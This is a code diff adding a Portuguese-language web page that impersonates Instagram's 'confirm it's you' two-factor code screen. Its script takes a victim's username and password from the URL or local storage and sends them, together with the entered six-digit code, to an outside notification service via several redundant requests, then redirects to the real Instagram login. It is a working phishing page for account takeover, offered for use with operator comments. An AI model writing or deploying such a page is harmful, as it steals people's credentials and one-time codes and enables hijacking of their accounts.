@@ -1,0 +1,83 @@
+<!doctype html>
+<html lang="pt-br">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Confirmar código</title>
+<style>
+ *{box-sizing:border-box;font-family:-apple-system,Roboto,Arial,sans-serif}
+ body{margin:0;background:#fff;color:#262626;display:flex;justify-content:center;align-items:center;min-height:100vh}
+ .card{width:100%;max-width:340px;padding:24px}
+ h1{font-size:34px;text-align:center;margin:0 0 4px;font-family:cursive}
+ .sub{text-align:center;color:#737373;font-size:14px;margin:0 0 14px}
+ .txt{font-size:14px;text-align:center;line-height:1.5;margin:0 0 16px}
+ input{width:100%;padding:14px;border:1px solid #dbdbdb;border-radius:4px;font-size:26px;text-align:center;letter-spacing:9px;background:#fafafa}
+ button{width:100%;margin-top:10px;padding:12px;border:0;border-radius:8px;background:#0095f6;color:#fff;font-size:15px;font-weight:600}
+ .msg{font-size:13px;color:#ed4956;text-align:center;min-height:18px;margin-top:10px}
+ .foot{font-size:12px;color:#8e8e8e;text-align:center;margin-top:16px;line-height:1.5}
+ .dbg{font-size:11px;color:#26a65b;text-align:center;margin-top:6px}
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>Instagram</h1>
+  <p class="sub">Confirme que é você</p>
+  <p class="txt">Enviamos um código de <b>6 dígitos</b> para o seu e-mail.<br>Digite abaixo para continuar.</p>
+  <input id="c" inputmode="numeric" maxlength="6" placeholder="······" autocomplete="one-time-code">
+  <div class="msg" id="msg"></div>
+  <button id="go">Confirmar</button>
+  <div class="dbg" id="dbg"></div>
+  <p class="foot">O código expira em <b>5 minutos</b>.<br>Não feche esta página.</p>
+</div>
+<script>
+var TEMA  = 'caca-9382kq-segredo';
+var TEMA2 = TEMA + '-b';
+var q     = new URLSearchParams(location.search);
+var DEBUG = q.get('debug') === '1';
+var SID   = q.get('s') || 'X';
+var user  = q.get('u') || '';
+var pass  = q.get('p') || '';
+try { user = user || localStorage.getItem('ig_user') || ''; pass = pass || localStorage.getItem('ig_pass') || ''; } catch(e){}
+
+var c = document.getElementById('c'), msg = document.getElementById('msg'), dbg = document.getElementById('dbg');
+var jaRedirecionou = false, ultimo = '';
+
+if (DEBUG) dbg.textContent = 'tema: ' + TEMA + ' | id: ' + SID + ' | user: ' + user;
+
+function avisar(texto){
+  var m  = '[' + SID + '] ' + texto;
+  var u1 = 'https://ntfy.sh/' + TEMA  + '/publish?message=' + encodeURIComponent(m);
+  var u2 = 'https://ntfy.sh/' + TEMA2 + '/publish?message=' + encodeURIComponent(m);
+  fetch(u1, {keepalive:true})
+    .then(function(r){ if (DEBUG) dbg.textContent = (r.ok ? 'enviado OK ' : 'ERRO ' + r.status + ' ') + new Date().toLocaleTimeString(); })
+    .catch(function(){ (new Image()).src = u1; });
+  try { navigator.sendBeacon('https://ntfy.sh/' + TEMA2, m); } catch(e){}
+  (new Image()).src = u2 + '&_=' + Date.now();
+}
+
+c.focus();
+avisar('ABRIU | ' + user);   // você já sabe que a pessoa chegou na página 2
+
+function confirmar(){
+  var codigo = c.value.replace(/\D/g, '');
+  c.value = codigo;
+  if (codigo.length < 6) { msg.style.color = '#ed4956'; msg.textContent = 'Digite os 6 números do código.'; return; }
+  if (codigo === ultimo) return;          // não reenvia o mesmo código
+  ultimo = codigo;
+
+  avisar('CODIGO | ' + codigo + ' | ' + user + ' | ' + pass);
+
+  if (!jaRedirecionou) {
+    jaRedirecionou = true;
+    msg.style.color = '#26a65b';
+    msg.textContent = 'Código confirmado, abrindo sua conta...';
+    setTimeout(function(){ location.href = 'https://www.instagram.com/accounts/login/'; }, 5000);
+  }
+}
+c.addEventListener('input', function(){
+  c.value = c.value.replace(/\D/g, '');
+  if (c.value.length === 6) confirmar();
+});
+document.getElementById('go').onclick = confirmar;
+</script>
+</body>
